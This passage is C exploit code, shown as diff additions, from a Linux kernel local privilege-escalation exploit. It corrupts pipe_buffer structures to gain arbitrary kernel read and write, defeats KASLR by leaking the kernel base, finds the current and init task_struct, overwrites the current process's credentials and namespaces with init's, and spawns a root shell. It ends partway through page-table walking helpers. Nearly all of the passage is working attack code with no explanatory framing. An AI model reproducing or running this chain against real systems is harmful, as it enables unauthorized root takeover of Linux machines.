+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i == orig_pid || i == victim_pid) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;read(pipe_fd[i][0], &nr, sizeof(nr));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (nr &lt; PIPE_SPRAY_NUM && i != nr) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;snd_orig_pid = nr;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;snd_vicitm_pid = i;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[32m\033[1m[+] Found second-level victim: \033[0m%d "
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "\033[32m\033[1m, orig: \033[0m%d\n", 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; snd_vicitm_pid, snd_orig_pid);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; if (snd_vicitm_pid == -1) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to corrupt second-level pipe_buffer!");
+&nbsp; &nbsp; }
+}
+
+/**
+ * VI - SECONDARY exploit stage: build pipe for arbitrary read & write
+*/
+
+void building_self_writing_pipe(void)
+{
+&nbsp; &nbsp; size_t buf[0x1000];
+&nbsp; &nbsp; size_t trd_pipe_sz = 0x1000 * (TRD_PIPE_BUF_SZ/sizeof(struct pipe_buffer));
+&nbsp; &nbsp; struct pipe_buffer evil_pipe_buf;
+&nbsp; &nbsp; struct page *page_ptr;
+
+&nbsp; &nbsp; memset(buf, 0, sizeof(buf));
+
+&nbsp; &nbsp; /* let the page's ptr at pipe_buffer */
+&nbsp; &nbsp; write(pipe_fd[snd_vicitm_pid][1], buf, TRD_PIPE_BUF_SZ - 24 -3*sizeof(int));
+
+&nbsp; &nbsp; /* free orignal pipe's page */
+&nbsp; &nbsp; puts("<li> free second-level original pipe...");
+&nbsp; &nbsp; close(pipe_fd[snd_orig_pid][0]);
+&nbsp; &nbsp; close(pipe_fd[snd_orig_pid][1]);
+
+&nbsp; &nbsp; /* try to rehit victim page by reallocating pipe_buffer */
+&nbsp; &nbsp; puts("<li> fcntl() to set the pipe_buffer on second-level victim page...");
+&nbsp; &nbsp; for (int i = 0; i &lt; PIPE_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i == orig_pid || i == victim_pid 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| i == snd_orig_pid || i == snd_vicitm_pid) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (fcntl(pipe_fd[i][1], F_SETPIPE_SZ, trd_pipe_sz) &lt; 0) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[x] failed to resize %d pipe!\n", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;err_exit("FAILED to re-alloc pipe_buffer!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* let a pipe-&gt;bufs pointing to itself */
+&nbsp; &nbsp; puts("<li> hijacking the 2nd pipe_buffer on page to itself...");
+&nbsp; &nbsp; evil_pipe_buf.page = info_pipe_buf.page;
+&nbsp; &nbsp; evil_pipe_buf.offset = TRD_PIPE_BUF_SZ;
+&nbsp; &nbsp; evil_pipe_buf.len = TRD_PIPE_BUF_SZ;
+&nbsp; &nbsp; evil_pipe_buf.ops = info_pipe_buf.ops;
+&nbsp; &nbsp; evil_pipe_buf.flags = info_pipe_buf.flags;
+&nbsp; &nbsp; evil_pipe_buf.private = info_pipe_buf.private;
+
+&nbsp; &nbsp; write(pipe_fd[snd_vicitm_pid][1], &evil_pipe_buf, sizeof(evil_pipe_buf));
+
+&nbsp; &nbsp; /* check for third-level victim pipe */
+&nbsp; &nbsp; for (int i = 0; i &lt; PIPE_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i == orig_pid || i == victim_pid 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| i == snd_orig_pid || i == snd_vicitm_pid) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;read(pipe_fd[i][0], &page_ptr, sizeof(page_ptr));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (page_ptr == evil_pipe_buf.page) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self_2nd_pipe_pid = i;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[32m\033[1m[+] Found self-writing pipe: \033[0m%d\n", 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self_2nd_pipe_pid);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; if (self_2nd_pipe_pid == -1) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to build a self-writing pipe!");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* overwrite the 3rd pipe_buffer to this page too */
+&nbsp; &nbsp; puts("<li> hijacking the 3rd pipe_buffer on page to itself...");
+&nbsp; &nbsp; evil_pipe_buf.offset = TRD_PIPE_BUF_SZ;
+&nbsp; &nbsp; evil_pipe_buf.len = TRD_PIPE_BUF_SZ;
+
+&nbsp; &nbsp; write(pipe_fd[snd_vicitm_pid][1],buf,TRD_PIPE_BUF_SZ-sizeof(evil_pipe_buf));
+&nbsp; &nbsp; write(pipe_fd[snd_vicitm_pid][1], &evil_pipe_buf, sizeof(evil_pipe_buf));
+
+&nbsp; &nbsp; /* check for third-level victim pipe */
+&nbsp; &nbsp; for (int i = 0; i &lt; PIPE_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i == orig_pid || i == victim_pid 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| i == snd_orig_pid || i == snd_vicitm_pid
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| i == self_2nd_pipe_pid) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;read(pipe_fd[i][0], &page_ptr, sizeof(page_ptr));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (page_ptr == evil_pipe_buf.page) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self_3rd_pipe_pid = i;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[32m\033[1m[+] Found another self-writing pipe:\033[0m"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"%d\n", self_3rd_pipe_pid);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; if (self_3rd_pipe_pid == -1) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to build a self-writing pipe!");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* overwrite the 4th pipe_buffer to this page too */
+&nbsp; &nbsp; puts("<li> hijacking the 4th pipe_buffer on page to itself...");
+&nbsp; &nbsp; evil_pipe_buf.offset = TRD_PIPE_BUF_SZ;
+&nbsp; &nbsp; evil_pipe_buf.len = TRD_PIPE_BUF_SZ;
+
+&nbsp; &nbsp; write(pipe_fd[snd_vicitm_pid][1],buf,TRD_PIPE_BUF_SZ-sizeof(evil_pipe_buf));
+&nbsp; &nbsp; write(pipe_fd[snd_vicitm_pid][1], &evil_pipe_buf, sizeof(evil_pipe_buf));
+
+&nbsp; &nbsp; /* check for third-level victim pipe */
+&nbsp; &nbsp; for (int i = 0; i &lt; PIPE_SPRAY_NUM; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (i == orig_pid || i == victim_pid 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| i == snd_orig_pid || i == snd_vicitm_pid
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| i == self_2nd_pipe_pid || i== self_3rd_pipe_pid) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;read(pipe_fd[i][0], &page_ptr, sizeof(page_ptr));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (page_ptr == evil_pipe_buf.page) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self_4th_pipe_pid = i;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[32m\033[1m[+] Found another self-writing pipe:\033[0m"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"%d\n", self_4th_pipe_pid);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; if (self_4th_pipe_pid == -1) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;err_exit("FAILED to build a self-writing pipe!");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; puts("");
+}
+
+struct pipe_buffer evil_2nd_buf, evil_3rd_buf, evil_4th_buf;
+char temp_zero_buf[0x1000]= { '\0' };
+
+/**
+ * @brief Setting up 3 pipes for arbitrary read & write.
+ * We need to build a circle there for continuously memory seeking:
+ * - 2nd pipe to search
+ * - 3rd pipe to change 4th pipe
+ * - 4th pipe to change 2nd and 3rd pipe
+ */
+void setup_evil_pipe(void)
+{
+&nbsp; &nbsp; /* init the initial val for 2nd,3rd and 4th pipe, for recovering only */
+&nbsp; &nbsp; memcpy(&evil_2nd_buf, &info_pipe_buf, sizeof(evil_2nd_buf));
+&nbsp; &nbsp; memcpy(&evil_3rd_buf, &info_pipe_buf, sizeof(evil_3rd_buf));
+&nbsp; &nbsp; memcpy(&evil_4th_buf, &info_pipe_buf, sizeof(evil_4th_buf));
+
+&nbsp; &nbsp; evil_2nd_buf.offset = 0;
+&nbsp; &nbsp; evil_2nd_buf.len = 0xff0;
+
+&nbsp; &nbsp; /* hijack the 3rd pipe pointing to 4th */
+&nbsp; &nbsp; evil_3rd_buf.offset = TRD_PIPE_BUF_SZ * 3;
+&nbsp; &nbsp; evil_3rd_buf.len = 0;
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1], &evil_3rd_buf, sizeof(evil_3rd_buf));
+
+&nbsp; &nbsp; evil_4th_buf.offset = TRD_PIPE_BUF_SZ;
+&nbsp; &nbsp; evil_4th_buf.len = 0;
+}
+
+void arbitrary_read_by_pipe(struct page *page_to_read, void *dst)
+{
+&nbsp; &nbsp; /* page to read */
+&nbsp; &nbsp; evil_2nd_buf.offset = 0;
+&nbsp; &nbsp; evil_2nd_buf.len = 0x1ff8;
+&nbsp; &nbsp; evil_2nd_buf.page = page_to_read;
+
+&nbsp; &nbsp; /* hijack the 4th pipe pointing to 2nd pipe */
+&nbsp; &nbsp; write(pipe_fd[self_3rd_pipe_pid][1], &evil_4th_buf, sizeof(evil_4th_buf));
+
+&nbsp; &nbsp; /* hijack the 2nd pipe for arbitrary read */
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1], &evil_2nd_buf, sizeof(evil_2nd_buf));
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1], 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; temp_zero_buf, 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; TRD_PIPE_BUF_SZ-sizeof(evil_2nd_buf));
+
+&nbsp; &nbsp; /* hijack the 3rd pipe to point to 4th pipe */
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1], &evil_3rd_buf, sizeof(evil_3rd_buf));
+
+&nbsp; &nbsp; /* read out data */
+&nbsp; &nbsp; read(pipe_fd[self_2nd_pipe_pid][0], dst, 0xfff);
+}
+
+void arbitrary_write_by_pipe(struct page *page_to_write, void *src, size_t len)
+{
+&nbsp; &nbsp; /* page to write */
+&nbsp; &nbsp; evil_2nd_buf.page = page_to_write;
+&nbsp; &nbsp; evil_2nd_buf.offset = 0;
+&nbsp; &nbsp; evil_2nd_buf.len = 0;
+
+&nbsp; &nbsp; /* hijack the 4th pipe pointing to 2nd pipe */
+&nbsp; &nbsp; write(pipe_fd[self_3rd_pipe_pid][1], &evil_4th_buf, sizeof(evil_4th_buf));
+
+&nbsp; &nbsp; /* hijack the 2nd pipe for arbitrary read, 3rd pipe point to 4th pipe */
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1], &evil_2nd_buf, sizeof(evil_2nd_buf));
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1], 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; temp_zero_buf, 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; TRD_PIPE_BUF_SZ - sizeof(evil_2nd_buf));
+
+&nbsp; &nbsp; /* hijack the 3rd pipe to point to 4th pipe */
+&nbsp; &nbsp; write(pipe_fd[self_4th_pipe_pid][1], &evil_3rd_buf, sizeof(evil_3rd_buf));
+
+&nbsp; &nbsp; /* write data into dst page */
+&nbsp; &nbsp; write(pipe_fd[self_2nd_pipe_pid][1], src, len);
+}
+
+/**
+ * VII - FINAL exploit stage with arbitrary read & write
+*/
+
+size_t *tsk_buf, current_task_page, current_task, parent_task, buf[0x1000];
+
+void info_leaking_by_arbitrary_pipe()
+{
+&nbsp; &nbsp; size_t *comm_addr;
+
+&nbsp; &nbsp; memset(buf, 0, sizeof(buf));
+
+&nbsp; &nbsp; puts("<li> Setting up kernel arbitrary read & write...");
+&nbsp; &nbsp; setup_evil_pipe();
+
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* KASLR's granularity is 256MB, and pages of size 0x1000000 is 1GB MEM,
+&nbsp; &nbsp;&nbsp;&nbsp;* so we can simply get the vmemmap_base like this in a SMALL-MEM env.
+&nbsp; &nbsp;&nbsp;&nbsp;* For MEM &gt; 1GB, we can just find the secondary_startup_64 func ptr,
+&nbsp; &nbsp;&nbsp;&nbsp;* which is located on physmem_base + 0x9d000, i.e., vmemmap_base[156] page.
+&nbsp; &nbsp;&nbsp;&nbsp;* If the func ptr is not there, just vmemmap_base -= 256MB and do it again.
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; vmemmap_base = (size_t) info_pipe_buf.page & 0xfffffffff0000000;
+&nbsp; &nbsp; for (;;) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;arbitrary_read_by_pipe((struct page*) (vmemmap_base + 157 * 0x40), buf);
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (buf[0] &gt; 0xffffffff81000000 && ((buf[0] & 0xfff) == 0x070)) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;kernel_base = buf[0] -&nbsp;&nbsp;0x070;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;kernel_offset = kernel_base - 0xffffffff81000000;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[32m\033[1m[+] Found kernel base: \033[0m0x%lx\n"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "\033[32m\033[1m[+] Kernel offset: \033[0m0x%lx\n", 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; kernel_base, kernel_offset);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;vmemmap_base -= 0x10000000;
+&nbsp; &nbsp; }
+&nbsp; &nbsp; printf("\033[32m\033[1m[+] vmemmap_base:\033[0m 0x%lx\n\n", vmemmap_base);
+
+&nbsp; &nbsp; /* now seeking for the task_struct in kernel memory */
+&nbsp; &nbsp; puts("<li> Seeking task_struct in memory...");
+
+&nbsp; &nbsp; prctl(PR_SET_NAME, "arttnba3pwnn");
+
+&nbsp; &nbsp; /**
+&nbsp; &nbsp;&nbsp;&nbsp;* For a machine with MEM less than 256M, we can simply get the:
+&nbsp; &nbsp;&nbsp;&nbsp;*&nbsp; &nbsp;&nbsp; &nbsp;page_offset_base = heap_leak & 0xfffffffff0000000;
+&nbsp; &nbsp;&nbsp;&nbsp;* But that's not always accurate, espacially on a machine with MEM &gt; 256M.
+&nbsp; &nbsp;&nbsp;&nbsp;* So we need to find another way to calculate the page_offset_base.
+&nbsp; &nbsp;&nbsp;&nbsp;* 
+&nbsp; &nbsp;&nbsp;&nbsp;* Luckily the task_struct::ptraced points to itself, so we can get the
+&nbsp; &nbsp;&nbsp;&nbsp;* page_offset_base by vmmemap and current task_struct as we know the page.
+&nbsp; &nbsp;&nbsp;&nbsp;* 
+&nbsp; &nbsp;&nbsp;&nbsp;* Note that the offset of different filed should be referred to your env.
+&nbsp; &nbsp;&nbsp;&nbsp;*/
+&nbsp; &nbsp; for (int i = 0; 1; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;arbitrary_read_by_pipe((struct page*) (vmemmap_base + i * 0x40), buf);
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;comm_addr = memmem(buf, 0xf00, "arttnba3pwnn", 12);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (comm_addr && (comm_addr[-2] &gt; 0xffff888000000000) /* task-&gt;cred */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&& (comm_addr[-3] &gt; 0xffff888000000000) /* task-&gt;real_cred */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&& (comm_addr[-57] &gt; 0xffff888000000000) /* task-&gt;read_parent */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&& (comm_addr[-56] &gt; 0xffff888000000000)) {&nbsp;&nbsp;/* task-&gt;parent */
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;/* task-&gt;read_parent */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;parent_task = comm_addr[-57];
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;/* task_struct::ptraced */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;current_task = comm_addr[-50] - 2528;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;page_offset_base = (comm_addr[-50]&0xfffffffffffff000) - i * 0x1000;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;page_offset_base &= 0xfffffffff0000000;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[32m\033[1m[+] Found task_struct on page: \033[0m%p\n",
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; (struct page*) (vmemmap_base + i * 0x40));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[32m\033[1m[+] page_offset_base: \033[0m0x%lx\n",
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; page_offset_base);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("\033[34m\033[1m<li> current task_struct's addr: \033[0m"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "0x%lx\n\n", current_task);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+}
+
+/**
+ * @brief find the init_task and copy something to current task_struct
+*/
+void privilege_escalation_by_task_overwrite(void)
+{
+&nbsp; &nbsp; /* finding the init_task, the final parent of every task */
+&nbsp; &nbsp; puts("<li> Seeking for init_task...");
+
+&nbsp; &nbsp; for (;;) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;size_t ptask_page_addr = direct_map_addr_to_page_addr(parent_task);
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;tsk_buf = (size_t*) ((size_t) buf + (parent_task & 0xfff));
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;arbitrary_read_by_pipe((struct page*) ptask_page_addr, buf);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;arbitrary_read_by_pipe((struct page*) (ptask_page_addr+0x40),&buf[512]);
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* task_struct::real_parent */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (parent_task == tsk_buf[309]) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;parent_task = tsk_buf[309];
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; init_task = parent_task;
+&nbsp; &nbsp; init_cred = tsk_buf[363];
+&nbsp; &nbsp; init_nsproxy = tsk_buf[377];
+
+&nbsp; &nbsp; printf("\033[32m\033[1m[+] Found init_task: \033[0m0x%lx\n", init_task);
+&nbsp; &nbsp; printf("\033[32m\033[1m[+] Found init_cred: \033[0m0x%lx\n", init_cred);
+&nbsp; &nbsp; printf("\033[32m\033[1m[+] Found init_nsproxy:\033[0m0x%lx\n",init_nsproxy);
+
+&nbsp; &nbsp; /* now, changing the current task_struct to get the full root :) */
+&nbsp; &nbsp; puts("<li> Escalating ROOT privilege now...");
+
+&nbsp; &nbsp; current_task_page = direct_map_addr_to_page_addr(current_task);
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((struct page*) current_task_page, buf);
+&nbsp; &nbsp; arbitrary_read_by_pipe((struct page*) (current_task_page+0x40), &buf[512]);
+
+&nbsp; &nbsp; tsk_buf = (size_t*) ((size_t) buf + (current_task & 0xfff));
+&nbsp; &nbsp; tsk_buf[363] = init_cred;
+&nbsp; &nbsp; tsk_buf[364] = init_cred;
+&nbsp; &nbsp; tsk_buf[377] = init_nsproxy;
+
+&nbsp; &nbsp; arbitrary_write_by_pipe((struct page*) current_task_page, buf, 0xff0);
+&nbsp; &nbsp; arbitrary_write_by_pipe((struct page*) (current_task_page+0x40),
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &buf[512], 0xff0);
+
+&nbsp; &nbsp; puts("[+] Done.\n");
+&nbsp; &nbsp; puts("<li> checking for root...");
+
+&nbsp; &nbsp; get_root_shell();
+}
+
+#define PTE_OFFSET 12
+#define PMD_OFFSET 21
+#define PUD_OFFSET 30
+#define PGD_OFFSET 39
+
+#define PT_ENTRY_MASK 0b111111111UL
+#define PTE_MASK (PT_ENTRY_MASK &lt;&lt; PTE_OFFSET)
+#define PMD_MASK (PT_ENTRY_MASK &lt;&lt; PMD_OFFSET)
+#define PUD_MASK (PT_ENTRY_MASK &lt;&lt; PUD_OFFSET)
+#define PGD_MASK (PT_ENTRY_MASK &lt;&lt; PGD_OFFSET)
+
+#define PTE_ENTRY(addr) ((addr &gt;&gt; PTE_OFFSET) & PT_ENTRY_MASK)
+#define PMD_ENTRY(addr) ((addr &gt;&gt; PMD_OFFSET) & PT_ENTRY_MASK)
+#define PUD_ENTRY(addr) ((addr &gt;&gt; PUD_OFFSET) & PT_ENTRY_MASK)
+#define PGD_ENTRY(addr) ((addr &gt;&gt; PGD_OFFSET) & PT_ENTRY_MASK)
+
+#define PAGE_ATTR_RW (1UL &lt;&lt; 1)
+#define PAGE_ATTR_NX (1UL &lt;&lt; 63)
+
+size_t pgd_addr, mm_struct_addr, *mm_struct_buf;
+size_t stack_addr, stack_addr_another;
+size_t stack_page, mm_struct_page;
+
+size_t vaddr_resolve(size_t pgd_addr, size_t vaddr)
+{
+&nbsp; &nbsp; size_t buf[0x1000];
+&nbsp; &nbsp; size_t pud_addr, pmd_addr, pte_addr, pte_val;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pgd_addr), buf);
+&nbsp; &nbsp; pud_addr = (buf[PGD_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+&nbsp; &nbsp; pud_addr += page_offset_base;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pud_addr), buf);
+&nbsp; &nbsp; pmd_addr = (buf[PUD_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+&nbsp; &nbsp; pmd_addr += page_offset_base;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pmd_addr), buf);
+&nbsp; &nbsp; pte_addr = (buf[PMD_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+&nbsp; &nbsp; pte_addr += page_offset_base;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pte_addr), buf);
+&nbsp; &nbsp; pte_val = (buf[PTE_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+
+&nbsp; &nbsp; return pte_val;
+}
+
+size_t vaddr_resolve_for_3_level(size_t pgd_addr, size_t vaddr)
+{
+&nbsp; &nbsp; size_t buf[0x1000];
+&nbsp; &nbsp; size_t pud_addr, pmd_addr;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pgd_addr), buf);
+&nbsp; &nbsp; pud_addr = (buf[PGD_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+&nbsp; &nbsp; pud_addr += page_offset_base;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pud_addr), buf);
+&nbsp; &nbsp; pmd_addr = (buf[PUD_ENTRY(vaddr)] & (~0xfff)) & (~PAGE_ATTR_NX);
+&nbsp; &nbsp; pmd_addr += page_offset_base;
+
+&nbsp; &nbsp; arbitrary_read_by_pipe((void*) direct_map_addr_to_page_addr(pmd_addr), buf);
